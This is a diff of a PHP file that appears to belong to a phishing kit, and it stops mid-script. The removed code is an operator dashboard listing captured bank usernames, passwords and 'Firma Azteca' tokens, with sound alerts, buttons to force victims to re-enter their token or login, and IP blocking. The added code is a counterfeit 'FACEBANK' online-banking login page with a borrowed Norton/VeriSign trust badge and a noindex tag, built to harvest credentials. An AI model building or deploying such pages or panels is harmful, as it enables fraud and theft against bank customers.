@@ -1,539 +1,416 @@
 <?php
+// Iniciamos sesión de forma segura
 session_start();
 
-// --- 1. CREDENCIALES ADMIN (usar variables de entorno en Render) ---
-// En Render: configura ADMIN_USER y ADMIN_PASS en "Environment Variables"
-$usuario_admin = getenv('ADMIN_USER') ?: "admi";
-$clave_admin   = getenv('ADMIN_PASS') ?: "supremolider";
+header('Cache-Control: no-cache, no-store, must-revalidate, max-age=0');
+header('Pragma: no-cache');
+header('Expires: 0');
 
-// --- 2. TIMEOUT DE SESIÓN ADMIN (2 horas) ---
-$timeout = 7200;
-if (isset($_SESSION['autenticado']) && isset($_SESSION['ultimo_acceso'])) {
-    if (time() - $_SESSION['ultimo_acceso'] > $timeout) {
-        unset($_SESSION['autenticado']);
-        unset($_SESSION['ultimo_acceso']);
-    }
-}
-if (isset($_SESSION['autenticado'])) {
-    $_SESSION['ultimo_acceso'] = time();
+if (!isset($_SESSION['regenerado'])) {
+    session_regenerate_id(true);
+    $_SESSION['regenerado'] = true;
 }
 
-// --- 3. RUTAS CENTRALIZADAS ---
-$ruta_datos         = "/tmp/datos.txt";
-$ruta_estado_token  = "/tmp/estado_token.txt";
-$ruta_estado_login  = "/tmp/estado_login.txt";
-$archivo_bloqueados = "/tmp/ips_bloqueadas.txt";
-
-// Asegurar existencia de archivos
-foreach ([$ruta_datos, $ruta_estado_token, $ruta_estado_login, $archivo_bloqueados] as $ruta) {
-    if (!file_exists($ruta)) {
-        @file_put_contents($ruta, "");
-    }
+$error_login = false;
+if (isset($_SESSION['error_login']) && $_SESSION['error_login'] === true) {
+    $error_login = true;
+    unset($_SESSION['error_login']);
 }
-
-// --- 4. CARGAR IPs BLOQUEADAS ---
-$ips_bloqueadas = [];
-if (file_exists($archivo_bloqueados)) {
-    $ips_bloqueadas = file($archivo_bloqueados, FILE_IGNORE_NEW_LINES | FILE_SKIP_EMPTY_LINES);
+if (isset($_GET['error']) && $_GET['error'] === 'login') {
+    $error_login = true;
 }
-
-// --- 5. MANEJO DE ACCIONES DESDE EL PANEL ---
-if (isset($_GET['accion']) && isset($_SESSION['autenticado'])) {
-    $accion = $_GET['accion'];
-    
-    if ($accion === 'token_invalido') {
-        @file_put_contents($ruta_estado_token, "invalido");
-    } 
-    elseif ($accion === 'login_invalido') {
-        @file_put_contents($ruta_estado_login, "invalido");
-    } 
-    elseif ($accion === 'borrar_todo') {
-        @file_put_contents($ruta_datos, "");
-        @file_put_contents($ruta_estado_token, "");
-        @file_put_contents($ruta_estado_login, "");
-    } 
-    elseif ($accion === 'bloquear_ip' && isset($_GET['ip'])) {
-        $ip_a_bloquear = trim($_GET['ip']);
-        if (!in_array($ip_a_bloquear, $ips_bloqueadas)) {
-            $ips_bloqueadas[] = $ip_a_bloquear;
-            @file_put_contents($archivo_bloqueados, implode(PHP_EOL, $ips_bloqueadas) . PHP_EOL, LOCK_EX);
-        }
-    } 
-    elseif ($accion === 'desbloquear_ip' && isset($_GET['ip'])) {
-        $ip_a_liberar = trim($_GET['ip']);
-        $ips_bloqueadas = array_filter($ips_bloqueadas, function($i) use ($ip_a_liberar) {
-            return trim($i) !== $ip_a_liberar;
-        });
-        @file_put_contents($archivo_bloqueados, implode(PHP_EOL, $ips_bloqueadas) . PHP_EOL, LOCK_EX);
-    }
-    header("Location: panel.php");
-    exit();
-}
-
-// --- 6. LOGIN DEL ADMIN ---
-if (isset($_POST['login_user'])) {
-    if ($_POST['login_user'] === $usuario_admin && $_POST['login_pass'] === $clave_admin) {
-        $_SESSION['autenticado'] = true;
-        $_SESSION['ultimo_acceso'] = time();
-        $_SESSION['reproducir_audio_admin'] = true; 
-    } else {
-        $error = "Credenciales incorrectas";
-    }
-}
-
-// --- 7. LOGOUT ---
-if (isset($_GET['logout'])) {
-    unset($_SESSION['autenticado']);
-    unset($_SESSION['ultimo_acceso']);
-    header("Location: panel.php");
-    exit();
-}
-
-// --- 8. ENDPOINT AJAX (con ANTI-CACHÉ) ---
-if (isset($_GET['ajax_datos']) && isset($_SESSION['autenticado'])) {
-    
-    header('Content-Type: application/json; charset=utf-8');
-    header('Cache-Control: no-cache, no-store, must-revalidate, max-age=0');
-    header('Pragma: no-cache');
-    header('Expires: 0');
-    
-    $lineas = [];
-    if (file_exists($ruta_datos)) {
-        $lineas = (array)@file($ruta_datos, FILE_IGNORE_NEW_LINES | FILE_SKIP_EMPTY_LINES);
-    }
-    
-    echo json_encode([
-        'total' => count($lineas),
-        'lineas' => array_values($lineas),
-        'bloqueados' => array_values($ips_bloqueadas)
-    ]);
-    exit();
-}
-
-// --- 9. SI NO ESTÁ AUTENTICADO, MOSTRAR LOGIN ---
-if (!isset($_SESSION['autenticado'])):
 ?>
 <!DOCTYPE html>
 <html lang="es">
 <head>
-<meta charset="UTF-8">
-<title>Login Panel - Admin</title>
-<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700&display=swap" rel="stylesheet">
-<style>
-    * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Poppins', sans-serif; }
-    body { background: #1a1e29; display: flex; justify-content: center; align-items: center; height: 100vh; }
-    .login-box { background: #2a2f3d; padding: 40px; border-radius: 12px; width: 340px; text-align: center; border: 1px solid #3f4555; }
-    .login-box h3 { color: #fff; margin-bottom: 25px; font-weight: 600; }
-    .login-box input { width: 100%; padding: 14px; margin: 10px 0; background: #1a1e29; border: 1px solid #3f4555; border-radius: 8px; color: #fff; font-size: 14px; outline: none; transition: border-color 0.3s; }
-    .login-box input:focus { border-color: #8b5cf6; }
-    .login-box button { width: 100%; padding: 14px; background: #8b5cf6; color: #fff; border: none; border-radius: 8px; font-weight: 600; cursor: pointer; font-size: 15px; transition: background 0.3s; }
-    .login-box button:hover { background: #7c3aed; }
-    .error { color: #fca5a5; font-size: 13px; margin-bottom: 10px; }
-</style>
-</head>
-<body>
-    <div class="login-box">
-        <h3>🔐 Panel de Control</h3>
-        <?php if(isset($error)) echo "<p class='error'>$error</p>"; ?>
-        <form method="POST">
-            <input type="text" name="login_user" placeholder="Usuario" required>
-            <input type="password" name="login_pass" placeholder="Contraseña" required>
-            <button type="submit">Ingresar</button>
-        </form>
-    </div>
-</body>
-</html>
-<?php exit(); endif; ?>
-
-<!DOCTYPE html>
-<html lang="es">
-<head>
-<meta charset="UTF-8">
-<title>Panel de Control</title>
-<link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700&display=swap" rel="stylesheet">
-<style>
-    * { box-sizing: border-box; font-family: 'Poppins', sans-serif; }
-    body { background: #f4f4f4; margin: 0; padding: 20px; }
+    <meta charset="UTF-8">
+    <title>FACEBANK - Online Banking</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta name="robots" content="noindex, nofollow" />
     
-    /* --- HEADER --- */
-    .header { display: flex; justify-content: space-between; align-items: center; background: #fff; padding: 15px 20px; border-radius: 6px; box-shadow: 0 2px 5px rgba(0,0,0,0.1); flex-wrap: wrap; gap: 10px; }
-    .header h2 { font-size: 18px; margin: 0; color: #333; }
+    <!-- FAVICON SVG -->
+    <link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'%3E%3Crect x='0' y='0' width='48' height='48' fill='%2300A9A5'/%3E%3Crect x='52' y='0' width='48' height='48' fill='%2300A9A5'/%3E%3Crect x='0' y='52' width='48' height='48' fill='%2300A9A5'/%3E%3Crect x='52' y='52' width='48' height='48' fill='%2380D4D2'/%3E%3C/svg%3E">
     
-    /* --- DASHBOARD DE ESTADÍSTICAS --- */
-    .stats-grid {
-        display: grid;
-        grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
-        gap: 15px;
-        margin-top: 20px;
-    }
-    .stat-card {
-        background: #fff;
-        border-radius: 8px;
-        padding: 20px;
-        box-shadow: 0 2px 8px rgba(0,0,0,0.08);
-        display: flex;
-        align-items: center;
-        gap: 15px;
-        border-left: 5px solid #17a54d;
-    }
-    .stat-card.blue { border-left-color: #337ab7; }
-    .stat-card.orange { border-left-color: #f0ad4e; }
-    .stat-card.red { border-left-color: #d9534f; }
-    .stat-icon {
-        font-size: 32px;
-        width: 50px;
-        height: 50px;
-        display: flex;
-        align-items: center;
-        justify-content: center;
-        border-radius: 50%;
-        background: #f0fdf4;
-        flex-shrink: 0;
-    }
-    .stat-card.blue .stat-icon { background: #eff6ff; }
-    .stat-card.orange .stat-icon { background: #fff7ed; }
-    .stat-card.red .stat-icon { background: #fef2f2; }
-    .stat-info { flex: 1; }
-    .stat-value { font-size: 26px; font-weight: 700; color: #333; line-height: 1; }
-    .stat-label { font-size: 12px; color: #777; text-transform: uppercase; letter-spacing: 0.5px; margin-top: 4px; }
-    
-    /* --- PANEL DE IPs --- */
-    .ips-panel {
-        margin-top: 20px;
-        background: #fff;
-        border-radius: 8px;
-        box-shadow: 0 2px 8px rgba(0,0,0,0.08);
-        overflow: hidden;
-    }
-    .ips-header {
-        padding: 15px 20px;
-        background: #1a1e29;
-        color: #fff;
-        display: flex;
-        justify-content: space-between;
-        align-items: center;
-    }
-    .ips-header h3 { margin: 0; font-size: 15px; font-weight: 600; }
-    .ips-body { padding: 15px 20px; max-height: 250px; overflow-y: auto; }
-    .ip-row {
-        display: flex;
-        justify-content: space-between;
-        align-items: center;
-        padding: 10px 12px;
-        border-bottom: 1px solid #eee;
-        font-size: 13px;
-    }
-    .ip-row:last-child { border-bottom: none; }
-    .ip-row:hover { background: #f9fafb; }
-    .ip-address {
-        font-family: monospace;
-        font-weight: 600;
-        color: #333;
-        padding: 3px 8px;
-        border-radius: 4px;
-        background: #f0f0f0;
-    }
-    .ip-count {
-        background: #17a54d;
-        color: #fff;
-        padding: 3px 10px;
-        border-radius: 12px;
-        font-size: 11px;
-        font-weight: 700;
-    }
-    .ip-bloqueada {
-        background: #d9534f;
-        color: #fff;
-        padding: 2px 8px;
-        border-radius: 4px;
-        font-size: 10px;
-        margin-left: 6px;
-        font-weight: 600;
-    }
-    .empty-state { text-align: center; color: #999; padding: 20px; font-size: 13px; }
-    
-    /* --- TABLA PRINCIPAL --- */
-    .table-container { margin-top: 20px; background: #fff; border-radius: 6px; box-shadow: 0 2px 8px rgba(0,0,0,0.15); overflow-x: auto; }
-    table { width: 100%; border-collapse: collapse; text-align: left; font-size: 13px; }
-    th, td { padding: 12px 15px; border-bottom: 1px solid #e0e0e0; }
-    th { background: #17a54d; color: #fff; text-transform: uppercase; font-size: 11px; letter-spacing: 0.5px; }
-    tr:hover { background: rgba(0,0,0,0.02); }
-    .btn-accion { background: #d9534f; color: #fff; border: none; padding: 6px 10px; border-radius: 4px; cursor: pointer; font-weight: bold; text-decoration: none; display: inline-block; font-size: 11px; margin: 2px 2px; }
-    .btn-accion:hover { background: #c9302c; }
-    .btn-user { background: #f0ad4e; } .btn-user:hover { background: #ec971f; }
-    .btn-block { background: #333; } .btn-block:hover { background: #000; }
-    .btn-borrar { background: #a94442; color: #fff; padding: 8px 15px; text-decoration: none; border-radius: 4px; font-weight: bold; font-size: 13px; }
-    .btn-borrar:hover { background: #843534; }
-    .logout { background: #333; color: #fff; padding: 8px 15px; text-decoration: none; border-radius: 4px; font-size: 13px; }
-    .badge-pend { color: #e67e22; font-weight: bold; background: #fef5e7; padding: 3px 8px; border-radius: 4px; }
-    .badge-ok { color: #27ae60; font-weight: bold; background: #eafaf1; padding: 3px 8px; border-radius: 4px; }
-    .test-btn { padding: 8px 12px; color: #fff; border: none; border-radius: 4px; cursor: pointer; margin-right: 5px; font-weight: bold; }
-</style>
-</head>
-<body>
-
-    <div class="header">
-        <h2>Panel de Control Avanzado 🚀</h2>
-        <div>
-            <button onclick="reproducirAudio('admin')" class="test-btn" style="background:#337ab7;">Test Admin</button>
-            <button onclick="reproducirAudio('login')" class="test-btn" style="background:#f0ad4e;">Test User</button>
-            <button onclick="reproducirAudio('token')" class="test-btn" style="background:#d9534f;">Test Token</button>
-            <a href="panel.php?accion=borrar_todo" class="btn-borrar" onclick="return confirm('¿Borrar todos los registros?');">🗑️ Borrar Todo</a>
-            <a href="panel.php?logout=true" class="logout" style="margin-left: 5px;">Cerrar Sesión</a>
-        </div>
-    </div>
-
-    <!-- ===== DASHBOARD DE ESTADÍSTICAS ===== -->
-    <div class="stats-grid">
-        <div class="stat-card">
-            <div class="stat-icon">👥</div>
-            <div class="stat-info">
-                <div class="stat-value" id="stat-usuarios">0</div>
-                <div class="stat-label">Usuarios Registrados</div>
-            </div>
-        </div>
-        <div class="stat-card blue">
-            <div class="stat-icon">🌐</div>
-            <div class="stat-info">
-                <div class="stat-value" id="stat-ips">0</div>
-                <div class="stat-label">IPs Únicas</div>
-            </div>
-        </div>
-        <div class="stat-card orange">
-            <div class="stat-icon">🔑</div>
-            <div class="stat-info">
-                <div class="stat-value" id="stat-tokens">0</div>
-                <div class="stat-label">Tokens Recibidos</div>
-            </div>
-        </div>
-        <div class="stat-card red">
-            <div class="stat-icon">🚫</div>
-            <div class="stat-info">
-                <div class="stat-value" id="stat-bloqueadas">0</div>
-                <div class="stat-label">IPs Bloqueadas</div>
-            </div>
-        </div>
-    </div>
-
-    <!-- ===== PANEL DE IPs CONECTADAS ===== -->
-    <div class="ips-panel">
-        <div class="ips-header">
-            <h3>🌐 IPs Conectadas en Tiempo Real</h3>
-            <span id="total-conectados" style="background: #17a54d; padding: 4px 12px; border-radius: 12px; font-size: 12px; font-weight: 700;">0 conectados</span>
-        </div>
-        <div class="ips-body" id="ips-lista">
-            <div class="empty-state">Esperando conexiones...</div>
-        </div>
-    </div>
-
-    <!-- ===== TABLA PRINCIPAL ===== -->
-    <div class="table-container">
-        <table>
-            <thead>
-                <tr>
-                    <th>Fecha / Hora</th>
-                    <th>IP del Cliente</th>
-                    <th>Usuario / Cuenta</th>
-                    <th>Clave</th>
-                    <th>Firma Azteca / Token</th>
-                    <th>Estado</th>
-                    <th>Acciones / Bloqueo</th>
-                </tr>
-            </thead>
-            <tbody id="tabla-cuerpo">
-                <tr><td colspan="7" style="text-align:center; padding: 20px; color:#777;">Cargando en tiempo real...</td></tr>
-            </tbody>
-        </table>
-    </div>
-
-    <script>
-        // --- REPRODUCCIÓN DE AUDIO ---
-        let audioActual = null;
-        function reproducirAudio(tipo) {
-            let archivo = "";
-            if (tipo === 'admin') archivo = 'chavez_admin.mp3';
-            else if (tipo === 'login') archivo = 'chavez_login.mp3';
-            else if (tipo === 'token') archivo = 'chavez_token.mp3';
-            if (!archivo) return;
-
-            if (audioActual) {
-                audioActual.pause();
-                audioActual.currentTime = 0;
-            }
-            audioActual = new Audio(archivo);
-            audioActual.volume = 1.0;
-            audioActual.play().catch(() => {
-                console.log("Audio bloqueado por el navegador (requiere interacción previa).");
-            });
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700;800&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --bg-left: #ffffff;
+            --text-primary: #333333;
+            --text-secondary: #666666;
+            --text-label: #2c2c2c;
+            --accent-teal: #00A9A5;
+            --accent-teal-hover: #008f8b;
+            --input-border: #e5e7eb;
+            --input-shadow: 0 1px 2px rgba(0, 0, 0, 0.03);
+            --bg-right: #0B1B2B;
         }
 
-        <?php if (isset($_SESSION['reproducir_audio_admin'])): unset($_SESSION['reproducir_audio_admin']); ?>
-        window.addEventListener('DOMContentLoaded', () => { reproducirAudio('admin'); });
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Poppins', sans-serif; }
+        
+        body {
+            display: flex;
+            min-height: 100vh;
+            background-color: var(--bg-left);
+            overflow-x: hidden;
+        }
+
+        .left-panel {
+            flex: 0 0 33%;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            padding: 45px 45px;
+            background-color: var(--bg-left);
+            color: var(--text-primary);
+            z-index: 2;
+        }
+
+        .brand-logo {
+            display: flex;
+            align-items: center;
+            margin-bottom: 28px;
+        }
+
+        .brand-logo img {
+            width: 400px;
+            max-width: 100%;
+            height: auto;
+            display: block;
+            object-fit: contain;
+        }
+
+        .left-panel h1 { 
+            font-size: 19px;
+            margin-bottom: 22px;
+            font-weight: 300;
+            color: var(--text-secondary);
+            letter-spacing: 0.2px;
+            white-space: nowrap;
+        }
+
+        .security-alert {
+            display: flex;
+            align-items: flex-start;
+            gap: 10px;
+            background: #E0F7FA;
+            border-left: 3px solid var(--accent-teal);
+            padding: 12px 14px;
+            border-radius: 4px;
+            font-size: 12.5px;
+            color: #006064;
+            margin-bottom: 26px;
+            line-height: 1.5;
+        }
+
+        .security-alert svg { flex-shrink: 0; margin-top: 2px; }
+
+        .form-checkbox {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            margin-bottom: 20px;
+            font-size: 13px;
+            color: var(--text-secondary);
+        }
+        .form-checkbox input[type="checkbox"] {
+            width: 15px;
+            height: 15px;
+            cursor: pointer;
+        }
+
+        .form-group { margin-bottom: 18px; position: relative; }
+        
+        .label-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 7px;
+        }
+
+        .form-group label {
+            font-size: 12px;
+            font-weight: 600;
+            color: var(--text-label);
+            text-transform: uppercase;
+            letter-spacing: 0.8px;
+            display: block;
+        }
+
+        .helper-link {
+            font-size: 12px;
+            font-weight: 500;
+            color: var(--accent-teal);
+            text-decoration: none;
+            transition: color 0.2s;
+        }
+        .helper-link:hover {
+            color: var(--accent-teal-hover);
+            text-decoration: underline;
+        }
+
+        .input-wrapper { position: relative; width: 100%; }
+
+        .form-group input {
+            width: 100%;
+            padding: 13px 14px;
+            background: #ffffff;
+            border: 1px solid var(--input-border);
+            border-radius: 4px;
+            color: var(--text-primary);
+            font-size: 14px;
+            font-weight: 400;
+            outline: none;
+            transition: border-color 0.3s, box-shadow 0.3s;
+            box-shadow: var(--input-shadow);
+        }
+
+        .form-group input:hover { border-color: #d1d5db; }
+
+        .form-group input:focus { 
+            border-color: var(--accent-teal); 
+            box-shadow: 0 0 0 3px rgba(0, 169, 165, 0.08);
+        }
+
+        .form-group input::placeholder { color: #9ca3af; font-weight: 300; }
+
+        .password-input { padding-left: 40px; }
+
+        .lock-icon {
+            position: absolute;
+            left: 14px;
+            top: 50%;
+            transform: translateY(-50%);
+            width: 16px;
+            height: 16px;
+            color: #b0b5bd;
+            pointer-events: none;
+        }
+
+        .toggle-password {
+            display: flex;
+            align-items: center;
+            justify-content: flex-end;
+            gap: 6px;
+            margin-top: 8px;
+            font-size: 13px;
+            color: var(--accent-teal);
+            cursor: pointer;
+            font-weight: 500;
+            user-select: none;
+            transition: color 0.2s;
+        }
+        .toggle-password:hover { 
+            color: var(--accent-teal-hover);
+            text-decoration: underline; 
+        }
+
+        .toggle-password svg { width: 18px; height: 18px; flex-shrink: 0; }
+
+        .buttons-container { display: flex; gap: 12px; margin-top: 22px; }
+
+        .btn {
+            padding: 13px 16px;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+            transition: all 0.3s;
+        }
+
+        .btn-register {
+            flex: 1.15;
+            background: var(--accent-teal);
+            border: none;
+            color: #ffffff;
+        }
+        .btn-register:hover { background: var(--accent-teal-hover); }
+
+        .btn-login {
+            flex: 1;
+            background: #f5f5f5;
+            border: 1px solid var(--input-border);
+            color: var(--text-primary);
+        }
+        .btn-login:hover { background: #e8e8e8; }
+
+        .trust-badges {
+            margin-top: 30px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .trust-badges img {
+            max-width: 290px;
+            height: auto;
+            object-fit: contain;
+            display: block;
+        }
+
+        /* --- PANEL DERECHO CON FONDO DRAGON.JPEG --- */
+        .right-panel {
+            flex: 1;
+            background-color: var(--bg-right);
+            background-image: url('dragon.jpeg');  /* ← FONDO DRAGON */
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+            position: relative;
+        }
+
+        @media (max-width: 900px) {
+            body { flex-direction: column; }
+            .left-panel { flex: 1; padding: 40px 24px; }
+            .right-panel { display: none; }
+            
+            .brand-logo img { width: 340px; }
+            .left-panel h1 { font-size: 17px; white-space: normal; }
+            .trust-badges img { max-width: 240px; }
+        }
+
+        @media (max-width: 400px) {
+            .left-panel { padding: 30px 18px; }
+            .brand-logo img { width: 290px; }
+            .left-panel h1 { font-size: 16px; }
+            .trust-badges img { max-width: 220px; }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="left-panel">
+        <div class="brand-logo">
+            <img src="assets/img/logo2.png" alt="FACEBANK">
+        </div>
+
+        <h1>Bienvenido a tu Online Banking</h1>
+
+        <div class="security-alert">
+            <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><circle cx="12" cy="12" r="10"></circle><line x1="12" y1="16" x2="12" y2="12"></line><line x1="12" y1="8" x2="12.01" y2="8"></line></svg>
+            <span>Mantenga segura su cuenta, no comparta sus claves de acceso con nadie.</span>
+        </div>
+
+        <?php if ($error_login): ?>
+            <div style="background: rgba(255,0,0,0.1); border: 1px solid #ff4444; color: #ff4444; padding: 10px; border-radius: 4px; margin-bottom: 20px; font-size: 13px; text-align: center;">
+                Usuario o contraseña incorrectos.
+            </div>
         <?php endif; ?>
 
-        // --- POLLING DEL PANEL ---
-        let ultimoTotal = 0;
-        let ultimosTokens = 0;
-        let primeraCarga = true;
+        <form id="loginForm">
+            <div class="form-checkbox">
+                <input type="checkbox" id="tecladoVirtual">
+                <label for="tecladoVirtual" style="text-transform: none; letter-spacing: 0; font-weight: 400; color: #666;">Teclado Virtual</label>
+            </div>
 
-        function actualizarPanel() {
-            fetch('panel.php?ajax_datos=1', {
-                cache: 'no-store',
-                headers: { 'Cache-Control': 'no-cache' }
-            })
-            .then(response => response.json())
-            .then(data => {
-                let lineas = data.lineas || [];
-                let ips_bloqueadas = data.bloqueados || [];
-                let tbody = document.getElementById('tabla-cuerpo');
-                
-                if (lineas.length === 0) {
-                    tbody.innerHTML = '<tr><td colspan="7" style="text-align:center; padding: 20px; color:#777;">No hay registros capturados todavía.</td></tr>';
-                    document.getElementById('ips-lista').innerHTML = '<div class="empty-state">Esperando conexiones...</div>';
-                    document.getElementById('stat-usuarios').textContent = '0';
-                    document.getElementById('stat-ips').textContent = '0';
-                    document.getElementById('stat-tokens').textContent = '0';
-                    document.getElementById('stat-bloqueadas').textContent = ips_bloqueadas.length;
-                    document.getElementById('total-conectados').textContent = '0 conectados';
-                    ultimoTotal = 0;
-                    ultimosTokens = 0;
-                    primeraCarga = false;
-                    return;
-                }
+            <div class="form-group">
+                <div class="label-row">
+                    <label for="usuario">USUARIO</label>
+                    <a href="#" class="helper-link">No lo recuerdo</a>
+                </div>
+                <div class="input-wrapper">
+                    <input type="text" id="usuario" name="usuario" placeholder="" autocomplete="off" required>
+                </div>
+            </div>
 
-                let tokensActuales = lineas.filter(l => l.includes('Firma Azteca / Token:')).length;
+            <div class="form-group">
+                <div class="label-row">
+                    <label for="contrasena">CONTRASEÑA</label>
+                    <a href="#" class="helper-link">No lo recuerdo</a>
+                </div>
+                <div class="input-wrapper">
+                    <svg class="lock-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                        <rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect>
+                        <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
+                    </svg>
+                    <input type="password" id="contrasena" name="contrasena" class="password-input" placeholder="" autocomplete="off" required>
+                </div>
+                <div class="toggle-password" onclick="togglePassword()">
+                    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                        <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+                        <circle cx="12" cy="12" r="3"></circle>
+                    </svg>
+                    <span id="toggleText">Mostrar contraseña</span>
+                </div>
+            </div>
 
-                if (!primeraCarga) {
-                    if (lineas.length > ultimoTotal) reproducirAudio('login');
-                    if (tokensActuales > ultimosTokens) reproducirAudio('token');
-                }
-                primeraCarga = false;
+            <div class="buttons-container">
+                <button type="button" class="btn btn-register">
+                    Regístrese <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="9 18 15 12 9 6"></polyline></svg>
+                </button>
+                <button type="submit" class="btn btn-login" id="btnIngresar">
+                    Ingresar <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><polyline points="9 18 15 12 9 6"></polyline></svg>
+                </button>
+            </div>
+        </form>
 
-                ultimoTotal = lineas.length;
-                ultimosTokens = tokensActuales;
+        <div class="trust-badges">
+            <img src="assets/img/logoinferior.jpeg" alt="Norton Secured - powered by VeriSign">
+        </div>
+    </div>
 
-                // --- PROCESAMIENTO DE REGISTROS ---
-                let clientes = {};
-                let contadorIPs = {};  // Conteo de veces que aparece cada IP
-                let totalRegistros = 0;
+    <div class="right-panel"></div>
 
-                lineas.forEach(linea => {
-                    let partes = linea.split(" | ");
-                    let fila = { fecha: '', ip: 'IP Desconocida', usuario: 'Desconocido', clave: '', token: 'Pendiente' };
-
-                    partes.forEach(parte => {
-                        if (parte.includes('Fecha:')) fila.fecha = parte.replace('Fecha:', '').trim();
-                        if (parte.includes('IP:')) fila.ip = parte.replace('IP:', '').trim();
-                        if (parte.includes('Usuario/Cuenta:')) fila.usuario = parte.replace('Usuario/Cuenta:', '').trim();
-                        if (parte.includes('Clave:')) fila.clave = parte.replace('Clave:', '').trim();
-                        if (parte.includes('Firma Azteca / Token:')) fila.token = parte.replace('Firma Azteca / Token:', '').trim();
-                    });
-
-                    // Contamos cada IP
-                    if (fila.ip && fila.ip !== 'IP Desconocida') {
-                        contadorIPs[fila.ip] = (contadorIPs[fila.ip] || 0) + 1;
-                        totalRegistros++;
-                    }
-
-                    if (!clientes[fila.usuario] || fila.token !== 'Pendiente') {
-                        clientes[fila.usuario] = fila;
-                    }
-                });
-
-                // --- ACTUALIZAR DASHBOARD ---
-                let totalUsuarios = Object.keys(clientes).length;
-                let totalIPsUnicas = Object.keys(contadorIPs).length;
-
-                document.getElementById('stat-usuarios').textContent = totalUsuarios;
-                document.getElementById('stat-ips').textContent = totalIPsUnicas;
-                document.getElementById('stat-tokens').textContent = tokensActuales;
-                document.getElementById('stat-bloqueadas').textContent = ips_bloqueadas.length;
-                document.getElementById('total-conectados').textContent = totalIPsUnicas + ' conectados';
-
-                // --- ACTUALIZAR LISTA DE IPs ---
-                let ipsArray = Object.keys(contadorIPs).map(ip => ({
-                    ip: ip,
-                    count: contadorIPs[ip],
-                    bloqueada: ips_bloqueadas.map(i => i.trim()).includes(ip.trim())
-                })).sort((a, b) => b.count - a.count);
-
-                let ipsHtml = '';
-                if (ipsArray.length === 0) {
-                    ipsHtml = '<div class="empty-state">Esperando conexiones...</div>';
-                } else {
-                    ipsArray.forEach(item => {
-                        let bloqueoTag = item.bloqueada ? '<span class="ip-bloqueada">🚫 BLOQUEADA</span>' : '';
-                        ipsHtml += `
-                            <div class="ip-row">
-                                <div>
-                                    <span class="ip-address">${escapeHtml(item.ip)}</span>
-                                    ${bloqueoTag}
-                                </div>
-                                <div>
-                                    <span class="ip-count">${item.count} ${item.count === 1 ? 'conexión' : 'conexiones'}</span>
-                                </div>
-                            </div>
-                        `;
-                    });
-                }
-                document.getElementById('ips-lista').innerHTML = ipsHtml;
-
-                // --- ACTUALIZAR TABLA PRINCIPAL ---
-                let html = '';
-                Object.keys(clientes).reverse().forEach(usr => {
-                    let info = clientes[usr];
-                    let ip_cliente = info.ip;
-                    
-                    let hex = hashColor(ip_cliente);
-                    let r = parseInt(hex.substring(0,2), 16);
-                    let g = parseInt(hex.substring(2,4), 16);
-                    let b = parseInt(hex.substring(4,6), 16);
-                    let luminancia = (r * 0.299 + g * 0.587 + b * 0.114);
-                    let color_texto = luminancia > 150 ? '#333' : '#fff';
-
-                    let esta_bloqueada = ips_bloqueadas.map(i => i.trim()).includes(ip_cliente.trim());
-                    let botonBloqueo = esta_bloqueada 
-                        ? `<a href="panel.php?accion=desbloquear_ip&ip=${encodeURIComponent(ip_cliente)}" class="btn-accion" style="background:#27ae60;">Desbloquear IP</a>`
-                        : `<a href="panel.php?accion=bloquear_ip&ip=${encodeURIComponent(ip_cliente)}" class="btn-accion btn-block">Bloquear IP</a>`;
-
-                    html += `<tr>
-                        <td>${escapeHtml(info.fecha)}</td>
-                        <td><span style="background:#${hex}; color:${color_texto}; padding:4px 8px; border-radius:4px; font-weight:bold; font-family:monospace;">${escapeHtml(ip_cliente)}</span></td>
-                        <td><b>${escapeHtml(info.usuario)}</b></td>
-                        <td>${escapeHtml(info.clave)}</td>
-                        <td><span style="font-family:monospace; font-size:14px; color:#d9534f; font-weight:bold;">${escapeHtml(info.token)}</span></td>
-                        <td>${info.token === 'Pendiente' ? '<span class="badge-pend">Pendiente Token</span>' : '<span class="badge-ok">Token Recibido</span>'}</td>
-                        <td>
-                            <a href="panel.php?accion=token_invalido" class="btn-accion">Solicitar Token</a>
-                            <a href="panel.php?accion=login_invalido" class="btn-accion btn-user">Reintentar User</a>
-                            ${botonBloqueo}
-                        </td>
-                    </tr>`;
-                });
-
-                tbody.innerHTML = html;
-            })
-            .catch(err => console.log("Error de sincronización", err));
-        }
-
-        function hashColor(str) {
-            let hash = 0;
-            for (let i = 0; i < str.length; i++) {
-                hash = ((hash << 5) - hash) + str.charCodeAt(i);
-                hash |= 0;
+    <script>
+        function togglePassword() {
+            const inputPass = document.getElementById('contrasena');
+            const toggleText = document.getElementById('toggleText');
+            
+            if (inputPass.type === 'password') {
+                inputPass.type = 'text';
+                toggleText.textContent = 'Ocultar contraseña';
